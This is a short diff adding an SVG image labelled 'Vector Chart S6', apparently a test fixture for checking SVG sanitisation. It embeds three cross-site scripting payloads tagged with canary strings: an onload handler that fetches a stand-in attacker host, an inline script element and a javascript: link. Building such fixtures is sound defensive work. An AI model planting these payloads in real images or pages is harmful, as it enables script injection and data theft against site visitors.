@@ -1,0 +1,5 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="240" height="80" onload="fetch('http://evil.invalid/'+'CANARY_SVG_ONLOAD_992')">
+  <rect x="4" y="4" width="232" height="72" fill="#1e293b"/>
+  <script type="text/javascript">alert("CANARY_SVG_SCRIPT_991");</script>
+  <a href="javascript:alert('CANARY_SVG_JSURI_993')"><text x="20" y="45" fill="#ffffff">Vector Chart S6</text></a>
+</svg>
